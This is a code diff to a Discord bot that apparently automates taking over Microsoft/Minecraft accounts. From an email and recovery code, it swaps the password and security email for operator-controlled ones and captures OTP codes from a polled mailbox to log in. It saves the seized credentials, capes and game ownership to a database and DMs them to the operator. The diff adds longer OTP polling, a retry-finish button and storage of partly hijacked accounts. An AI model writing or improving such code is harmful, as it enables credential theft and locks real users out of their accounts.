@@ -21,8 +21,14 @@ const insertaccount = require("../../../db/insertaccount");
 const { failedembed } = require("../embeds/embedhandler");
 const { getAcc, initializesecure, updateStatus } = require("../process/helpers");
 const { queryParams } = require("../../../db/database");
-const { createOwnedAction } = require("../security/authz");
+const { createOwnedAction, assertActionOwner } = require("../security/authz");
 const generate = require("../generate");
+const generateuid = require("../generateuid");
+const mcregex = require("../utils/mcregex");
+
+const OTP_WAIT_TIMEOUT_MS = 540000; // 9 minutes (covers observed 4-8m Microsoft SMTP delays within 15m Discord defer)
+const EXISTING_OTP_LOOKBACK_MS = 15 * 60 * 1000;
+const EXISTING_OTP_CHECK_TIMEOUT_MS = 6000;
 
 /**
  * Load, auto-initialize, and normalize `secureconfig` for a Discord user.
@@ -50,7 +56,7 @@ async function loadUserSecureSettings(dbExec, userId) {
     }
 
     const row = settings[0];
-    if (row?.domain && (row.domain.includes("thapcamstore") || row.domain.trim() === "" || (row.domain.includes("Rotate") && row.domain !== defaultRotate))) {
+    if (row?.domain && (row.domain.trim() === "" || (row.domain.includes("Rotate") && row.domain !== defaultRotate))) {
         exec(`UPDATE secureconfig SET domain = ? WHERE user_id = ?`, [defaultRotate, userId]).catch(() => {});
         row.domain = defaultRotate;
     }
@@ -116,23 +122,134 @@ function pickSecEmailProof(proofs, targetSecEmail) {
     return matched || proofs[0];
 }
 
-async function couldntFullSecure(interaction, data, reason, uid) {
-    const recsecId = generate(32);
-    await createOwnedAction(queryParams, {
-        id: recsecId,
-        action: `copyrec|${interaction.user.id}|${data.email2}|${data.secEmail}|${data.password}|${data.recoveryCode}`,
-        ownerId: interaction.user.id
+async function sendSecureStatusNotice(interaction, uid, title, description = null) {
+    await initializesecure(uid);
+    if (interaction?.user?.id) {
+        await updateStatus(uid, "user_id", interaction.user.id).catch(() => {});
+    }
+
+    const embed = {
+        title: title || "This account is being automatically secured.",
+        color: 0x808080
+    };
+    if (description) {
+        embed.description = description;
+    }
+
+    const components = [
+        new ActionRowBuilder().addComponents(
+            new ButtonBuilder()
+                .setCustomId(`status|${uid}`)
+                .setLabel("⏳ Status")
+                .setStyle(ButtonStyle.Primary)
+        )
+    ];
+
+    const payload = { embeds: [embed], components };
+    if (interaction?.editReply && (interaction.deferred || interaction.replied)) {
+        await interaction.editReply(payload).catch(() => {});
+    }
+    if (interaction?.user?.send) {
+        await interaction.user.send(payload).catch(() => {});
+    }
+    return payload;
+}
+
+async function persistPartialRecoveryAccount({ uid, userId, data, mcign = null, reason = "Partial secure" }) {
+    if (!uid || !data?.email2 || !data?.secEmail || !data?.password) return false;
+    try {
+        await Promise.allSettled([
+            updateStatus(uid, "email", data.email2),
+            updateStatus(uid, "secemail", data.secEmail),
+            updateStatus(uid, "password", data.password),
+            data.recoveryCode ? updateStatus(uid, "recoverycode", data.recoveryCode) : Promise.resolve(),
+            updateStatus(uid, "status", `Partial secure: ${String(reason || "").slice(0, 120)}`)
+        ]);
+
+        if (!userId) return true;
+        const existing = await queryParams(`SELECT 1 FROM accounts WHERE uid = ?`, [uid]).catch(() => []);
+        if (existing && existing.length > 0) return true;
+
+        const currentEpoch = Math.floor(Date.now() / 1000);
+        const displayName = mcign && mcregex(mcign) ? mcign.trim() : "Partial Secure";
+        await queryParams(
+            `INSERT OR IGNORE INTO accounts (uid, user_id, username, ownsmc, capes, email, recoverycode, secemail, secretkey, password, stats_id, time) VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?)`,
+            [
+                uid,
+                userId,
+                displayName,
+                "Unknown",
+                "[]",
+                data.email2,
+                data.recoveryCode || "",
+                data.secEmail,
+                "Disabled",
+                data.password,
+                null,
+                currentEpoch
+            ]
+        );
+        await queryParams(
+            `INSERT INTO accountsbyuser (user_id, uid, time) VALUES (?, ?, ?)`,
+            [userId, uid, currentEpoch]
+        );
+        return true;
+    } catch (err) {
+        console.error("[OTP_RECOVERY_FLOW] Failed persisting partial recovery account:", err.message);
+        return false;
+    }
+}
+
+async function replaceAccountRow(acc, uid, userId, secureifnomc) {
+    if (uid) {
+        await queryParams(`DELETE FROM accounts WHERE uid = ?`, [uid]).catch(() => {});
+        await queryParams(`DELETE FROM accountsbyuser WHERE uid = ?`, [uid]).catch(() => {});
+    }
+    return insertaccount(acc, uid, userId, secureifnomc);
+}
+
+async function couldntFullSecure(interaction, data, reason, uid, mcign = null) {
+    await persistPartialRecoveryAccount({
+        uid,
+        userId: interaction?.user?.id,
+        data,
+        mcign,
+        reason
     });
 
-    if (uid) {
-        await updateStatus(uid, "status", `Failed: ${reason}`).catch(() => {});
-    }
+    const recsecId = generate(32);
+    const finishId = generate(32);
+    const ownerId = interaction.user.id;
+    const finishPayload = Buffer.from(
+        JSON.stringify({
+            email2: data.email2,
+            secEmail: data.secEmail,
+            password: data.password,
+            recoveryCode: data.recoveryCode || "",
+            uid: uid || "",
+            mcign: mcign || ""
+        }),
+        "utf8"
+    ).toString("base64");
+
+    await Promise.all([
+        createOwnedAction(queryParams, {
+            id: recsecId,
+            action: `copyrec|${ownerId}|${data.email2}|${data.secEmail}|${data.password}|${data.recoveryCode}`,
+            ownerId
+        }),
+        createOwnedAction(queryParams, {
+            id: finishId,
+            action: `finishrec|${ownerId}|${finishPayload}`,
+            ownerId
+        })
+    ]);
 
     const msg = {
         embeds: [
             new EmbedBuilder()
                 .setTitle(`⚠️ Couldn't full-secure: ${reason}`)
-                .setDescription("Account details below (click button to copy):")
+                .setDescription("Account details saved to DB & below. If Microsoft's email arrived late in `/mail`, click **Retry OTP Finish** below without resetting again:")
                 .addFields(
                     { name: "Email", value: "```\n" + data.email2 + "\n```", inline: true },
                     { name: "Security Email", value: "```\n" + data.secEmail + "\n```", inline: true },
@@ -146,14 +263,49 @@ async function couldntFullSecure(interaction, data, reason, uid) {
                 new ButtonBuilder()
                     .setCustomId(`copyrec|${recsecId}`)
                     .setLabel("📋 Copy Text")
-                    .setStyle(ButtonStyle.Secondary)
+                    .setStyle(ButtonStyle.Secondary),
+                new ButtonBuilder()
+                    .setCustomId(`finishrec|${finishId}`)
+                    .setLabel("🔄 Retry OTP Finish")
+                    .setStyle(ButtonStyle.Primary)
             )
         ],
         ephemeral: true
     };
 
-    await interaction.user.send(msg).catch(() => {});
-    return interaction.editReply(msg).catch(() => {});
+    if (interaction?.user?.send) {
+        await interaction.user.send(msg).catch(() => {});
+    }
+    if (interaction?.editReply && (interaction.deferred || interaction.replied)) {
+        return interaction.editReply(msg).catch(() => {});
+    }
+    if (interaction?.followUp) {
+        return interaction.followUp(msg).catch(() => {});
+    }
+    return null;
+}
+
+async function waitForRecoveryOtp(startTime, secEmail, timeoutMs = OTP_WAIT_TIMEOUT_MS, uid = null) {
+    const totalMs = Math.max(5000, Number(timeoutMs) || OTP_WAIT_TIMEOUT_MS);
+    const waitStart = Date.now();
+    let progressTimer = null;
+
+    if (uid) {
+        await updateStatus(uid, "status", `Waiting for Microsoft OTP email on ${secEmail} (up to ${Math.round(totalMs / 60000)}m)...`).catch(() => {});
+        progressTimer = setInterval(() => {
+            const elapsedMin = Math.max(1, Math.floor((Date.now() - waitStart) / 60000));
+            updateStatus(uid, "status", `Waiting for delayed Microsoft OTP email (${elapsedMin}m)...`).catch(() => {});
+        }, 60000);
+    }
+
+    try {
+        return await getEmailDescription(startTime, secEmail, true, false, totalMs);
+    } catch (err) {
+        console.error("[OTP_RECOVERY_FLOW] Error polling OTP:", err.message);
+        return null;
+    } finally {
+        if (progressTimer) clearInterval(progressTimer);
+    }
 }
 
 /**
@@ -284,6 +436,9 @@ async function extractRecoveryCodeFromHost(host, uid = null) {
  */
 async function secureHostViaRecovery({ host, email = null, mcign = null, settings, uid, ownerId = null }) {
     await initializesecure(uid);
+    if (ownerId) {
+        await updateStatus(uid, "user_id", ownerId).catch(() => {});
+    }
     await updateStatus(uid, "msauth", host).catch(() => {});
     if (email) {
         await updateStatus(uid, "email", email).catch(() => {});
@@ -382,17 +537,9 @@ async function secureHostViaRecovery({ host, email = null, mcign = null, setting
             return await buildPartialResult("Couldn't send OTP code to new security email!");
         }
 
-        let code = null;
-        const deadline = Date.now() + 120000;
-        while (Date.now() < deadline) {
-            try {
-                code = await getEmailDescription(time, recData.secEmail, true);
-                if (code) break;
-            } catch {}
-            await new Promise(r => setTimeout(r, 3000));
-        }
-
+        const code = await waitForRecoveryOtp(time, recData.secEmail, OTP_WAIT_TIMEOUT_MS, uid);
         if (!code) {
+            console.warn(`[OTP_RECOVERY_FLOW] Timed out waiting for OTP on ${recData.secEmail}`);
             return await buildPartialResult("OTP email wasn't captured in time.");
         }
 
@@ -449,7 +596,7 @@ async function secureViaExtractedRecovery({ client, interaction, host, email = n
     }
 
     const acc = result.acc;
-    await insertaccount(acc, uid, interaction.user.id, settings.secureifnomc);
+    await replaceAccountRow(acc, uid, interaction.user.id, settings.secureifnomc);
 
     const failedmsg = await failedembed(acc, uid);
     if (failedmsg.failed) {
@@ -463,10 +610,300 @@ async function secureViaExtractedRecovery({ client, interaction, host, email = n
     await interaction.editReply(accountmessage).catch(() => {});
 }
 
+function extractModalField(interaction, fieldId, index) {
+    try {
+        if (interaction.fields?.getTextInputValue) {
+            try {
+                const v = interaction.fields.getTextInputValue(fieldId);
+                if (v) return String(v).trim();
+            } catch {}
+        }
+        const raw = interaction.components?.[index]?.components?.[0]?.value;
+        return raw ? String(raw).trim() : "";
+    } catch {
+        return "";
+    }
+}
+
+/**
+ * Shared /recsecure modal handler for both mainbot and child bots.
+ * Guarantees status is never populated with unapplied credentials before recoveryCodeSecure succeeds,
+ * records clean failure reasons, and persists partially secured accounts to `accounts` if step 2 fails.
+ */
+async function handleRecsecureModal(client, interaction) {
+    try {
+        await interaction.deferReply({ ephemeral: true });
+    } catch (deferErr) {
+        console.error("[RECSECURE] Error deferring reply:", deferErr.message);
+    }
+
+    const processStartTime = Date.now();
+    const email = extractModalField(interaction, "email", 0);
+    const recoveryCode = extractModalField(interaction, "auth", 1);
+    const mcign = extractModalField(interaction, "username", 2) || null;
+
+    if (!email || !/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email)) {
+        return interaction.editReply({ content: "❌ Please enter a valid email address!" }).catch(() => {});
+    }
+    if (!recoveryCode || !/^[A-Za-z0-9]{5}-[A-Za-z0-9]{5}-[A-Za-z0-9]{5}-[A-Za-z0-9]{5}-[A-Za-z0-9]{5}$/.test(recoveryCode)) {
+        return interaction.editReply({
+            content: "❌ Please enter a valid 25-character recovery code (format: XXXXX-XXXXX-XXXXX-XXXXX-XXXXX)!"
+        }).catch(() => {});
+    }
+    if (mcign && !mcregex(mcign)) {
+        return interaction.editReply({ content: "❌ Please enter a valid Minecraft username!" }).catch(() => {});
+    }
+
+    const settings = await loadUserSecureSettings(queryParams, interaction.user.id);
+    const uid = await generateuid();
+    await sendSecureStatusNotice(
+        interaction,
+        uid,
+        "This account is being automatically secured, you will be DMed when finished",
+        `Target: \`${email}\` • UID: \`${uid}\``
+    );
+    await updateStatus(uid, "email", email).catch(() => {});
+    await updateStatus(uid, "status", "Re-securing via recovery code...").catch(() => {});
+
+    const { secEmail, password } = await getsecureinfo(settings);
+
+    let data = null;
+    try {
+        data = await recoveryCodeSecure(email, recoveryCode, secEmail, password);
+        console.log("[REC_SECURE] recoveryCodeSecure completed with status:", data ? (typeof data === "string" ? data : "success") : "failed");
+
+        const failStatusReply = async (statusMsg, replyMsg) => {
+            await updateStatus(uid, "status", `Failed: ${statusMsg}`).catch(() => {});
+            return interaction.editReply({ content: replyMsg, embeds: [], components: [] }).catch(() => {});
+        };
+
+        if (data === null) return failStatusReply("Invalid email address or reset error", "❌ Invalid email address");
+        if (data === "tfa") return failStatusReply("2FA is enabled", "❌ Cannot secure when 2FA is enabled.");
+        if (data === "invalid") return failStatusReply("Invalid recovery code", "❌ Invalid Recovery Code!");
+        if (data === "same") return failStatusReply("Microsoft rejected same password/secemail", "❌ You entered the same password or security email for securing or Microsoft is giving invalid responses!");
+        if (data?.error) return failStatusReply(data.error, `❌ An unexpected error occurred: ${data.error}`);
+        if (!data?.email2 || !data?.recoveryCode || !data?.secEmail || !data?.password) {
+            console.error("[REC_SECURE] Invalid data structure:", JSON.stringify(data, null, 2));
+            return failStatusReply("Invalid response from recoveryCodeSecure", "❌ An unexpected error occurred: Invalid data structure from securing process");
+        }
+
+        await Promise.allSettled([
+            updateStatus(uid, "email", data.email2),
+            updateStatus(uid, "secemail", data.secEmail),
+            updateStatus(uid, "password", data.password),
+            updateStatus(uid, "recoverycode", data.recoveryCode),
+            updateStatus(uid, "status", "Re-secured! Waiting for OTP to finish full secure...")
+        ]);
+        await autonotifier(settings?.subscribemail ?? 1, interaction.user.id, data.secEmail).catch(() => {});
+
+        const time = Date.now();
+        const profiles = await getCredentials(data.email2, false);
+        const proofs = profiles?.Credentials?.OtcLoginEligibleProofs;
+        if (!Array.isArray(proofs) || proofs.length === 0) {
+            return couldntFullSecure(interaction, data, "Failed to find sec emails.", uid, mcign);
+        }
+
+        const secEmail1 = pickSecEmailProof(proofs, data.secEmail);
+        const otpSent = await sendotp(data.email2, secEmail1.data);
+        const code = otpSent ? await waitForRecoveryOtp(time, data.secEmail, OTP_WAIT_TIMEOUT_MS, uid) : null;
+
+        if (!otpSent || !code) {
+            const reason = !otpSent
+                ? "Couldn't send OTP code!"
+                : "Microsoft sent no code email or it wasn't captured in time!";
+            return couldntFullSecure(interaction, data, reason, uid, mcign);
+        }
+
+        let host = null;
+        try {
+            host = await login({ email: data.email2, id: secEmail1.data, code }, null);
+        } catch (loginErr) {
+            console.error("[RECSECURE] Login error:", loginErr.message);
+        }
+
+        if (!host) {
+            return couldntFullSecure(interaction, data, "OTP login failed. Password & security email were changed successfully.", uid, mcign);
+        }
+
+        const rectaken = (Date.now() - processStartTime) / 1000;
+        const acc = await secure(host, settings, uid, mcign, {
+            preSecuredData: {
+                ...data,
+                initialRecoveryCode: recoveryCode
+            }
+        });
+        await replaceAccountRow(acc, uid, interaction.user.id, settings.secureifnomc);
+
+        const failedmsg = await failedembed(acc, uid);
+        if (failedmsg.failed) {
+            await interaction.followUp(failedmsg.failedmsg).catch(() => {});
+            await interaction.user.send(failedmsg.failedmsg).catch(() => {});
+            return;
+        }
+
+        acc.timeTaken = Math.round((parseFloat(acc.timeTaken) || 0) + rectaken);
+        const msg = await listAccount(acc, uid, client, interaction);
+        await interaction.followUp({ ...msg, ephemeral: true }).catch(() => {});
+        await interaction.user.send(msg).catch(() => {});
+    } catch (err) {
+        console.error("[RECSECURE] Unexpected error:", err);
+        if (data?.email2 && data?.password && data?.secEmail) {
+            return couldntFullSecure(interaction, data, err.message, uid, mcign);
+        }
+        await updateStatus(uid, "status", `Failed: ${err.message || "Unexpected error"}`).catch(() => {});
+        await interaction.editReply({
+            content: `❌ An unexpected error occurred during securing: ${err.message}`,
+            embeds: [],
+            components: []
+        }).catch(() => {});
+    }
+}
+
+/**
+ * Button handler (`finishrec|<id>`) to complete full securing using either an
+ * already-delivered delayed OTP email (last 15m) or a single fresh OTP without
+ * re-running recoveryCodeSecure.
+ */
+async function handleFinishRecButton(client, interaction) {
+    const [, finishId] = (interaction.customId || "").split("|");
+    const auth = await assertActionOwner(client, interaction, finishId, {
+        expectedType: "finishrec",
+        requiredChildCols: ["viewaccounts", "admin"]
+    });
+
+    if (!auth.ok) {
+        return interaction.reply({
+            content: auth.reason,
+            ephemeral: true
+        });
+    }
+
+    await interaction.deferReply({ ephemeral: true });
+
+    let payload = null;
+    try {
+        const rawB64 = auth.parts?.[2];
+        if (rawB64) {
+            payload = JSON.parse(Buffer.from(rawB64, "base64").toString("utf8"));
+        }
+    } catch (err) {
+        console.error("[FINISHREC] Invalid action payload:", err.message);
+    }
+
+    if (!payload?.email2 || !payload?.secEmail || !payload?.password) {
+        return interaction.editReply({
+            content: "❌ Stored recovery session payload is missing or corrupted.",
+            ephemeral: true
+        }).catch(() => {});
+    }
+
+    const uid = payload.uid || generateuid();
+    const mcign = payload.mcign || null;
+    const data = {
+        email2: payload.email2,
+        secEmail: payload.secEmail,
+        password: payload.password,
+        recoveryCode: payload.recoveryCode || ""
+    };
+
+    try {
+        const settings = await loadUserSecureSettings(queryParams, interaction.user.id);
+        await autonotifier(settings?.subscribemail ?? 1, interaction.user.id, data.secEmail).catch(() => {});
+        await updateStatus(uid, "status", "Checking delayed OTP / retrying finish...").catch(() => {});
+
+        const profiles = await getCredentials(data.email2, false);
+        const proofs = profiles?.Credentials?.OtcLoginEligibleProofs;
+        const secEmail1 = pickSecEmailProof(proofs, data.secEmail);
+        if (!secEmail1?.data) {
+            return couldntFullSecure(interaction, data, "Failed to find sec email proof on account.", uid, mcign);
+        }
+
+        const startWait = Date.now();
+        let usedExistingCode = false;
+        let code = await getEmailDescription(
+            startWait - EXISTING_OTP_LOOKBACK_MS,
+            data.secEmail,
+            true,
+            false,
+            EXISTING_OTP_CHECK_TIMEOUT_MS
+        ).catch(() => null);
+
+        if (code) {
+            usedExistingCode = true;
+            await updateStatus(uid, "status", "Found delayed OTP in mail! Logging in...").catch(() => {});
+        } else {
+            const time = Date.now();
+            const otpSent = await sendotp(data.email2, secEmail1.data);
+            if (!otpSent) {
+                return couldntFullSecure(interaction, data, "Couldn't send OTP code!", uid, mcign);
+            }
+            code = await waitForRecoveryOtp(time, data.secEmail, OTP_WAIT_TIMEOUT_MS, uid);
+            if (!code) {
+                return couldntFullSecure(interaction, data, "Microsoft sent no code email or it wasn't captured in time!", uid, mcign);
+            }
+        }
+
+        let host = await login({ email: data.email2, id: secEmail1.data, code }, null).catch((err) => {
+            console.error("[FINISHREC] Login error:", err.message);
+            return null;
+        });
+
+        if (!host && usedExistingCode) {
+            await updateStatus(uid, "status", "Previous delayed OTP expired; requesting fresh OTP...").catch(() => {});
+            const freshTime = Date.now();
+            const freshSent = await sendotp(data.email2, secEmail1.data);
+            if (freshSent) {
+                const freshCode = await waitForRecoveryOtp(freshTime, data.secEmail, OTP_WAIT_TIMEOUT_MS, uid);
+                if (freshCode) {
+                    host = await login({ email: data.email2, id: secEmail1.data, code: freshCode }, null).catch((err) => {
+                        console.error("[FINISHREC] Fresh OTP login error:", err.message);
+                        return null;
+                    });
+                }
+            }
+        }
+
+        if (!host) {
+            return couldntFullSecure(interaction, data, "OTP login failed. Password & security email remain secured.", uid, mcign);
+        }
+
+        const processStartTime = Date.now();
+        const acc = await secure(host, settings, uid, mcign, {
+            preSecuredData: {
+                ...data,
+                initialRecoveryCode: data.recoveryCode
+            }
+        });
+        await replaceAccountRow(acc, uid, interaction.user.id, settings.secureifnomc);
+
+        const failedmsg = await failedembed(acc, uid);
+        if (failedmsg.failed) {
+            await interaction.editReply(failedmsg.failedmsg).catch(() => {});
+            await interaction.user.send(failedmsg.failedmsg).catch(() => {});
+            return;
+        }
+
+        acc.timeTaken = Math.round((parseFloat(acc.timeTaken) || 0) + (Date.now() - processStartTime) / 1000);
+        const msg = await listAccount(acc, uid, client, interaction);
+        await interaction.editReply(msg).catch(() => {});
+        await interaction.user.send(msg).catch(() => {});
+    } catch (err) {
+        console.error("[FINISHREC] Unexpected error:", err);
+        return couldntFullSecure(interaction, data, err.message || "Unexpected error during retry", uid, mcign);
+    }
+}
+
 module.exports = {
     loadUserSecureSettings,
     pickSecEmailProof,
+    sendSecureStatusNotice,
+    persistPartialRecoveryAccount,
+    replaceAccountRow,
+    couldntFullSecure,
+    waitForRecoveryOtp,
     extractRecoveryCodeFromHost,
     secureHostViaRecovery,
-    secureViaExtractedRecovery
+    secureViaExtractedRecovery,
+    handleRecsecureModal,
+    handleFinishRecButton
 };
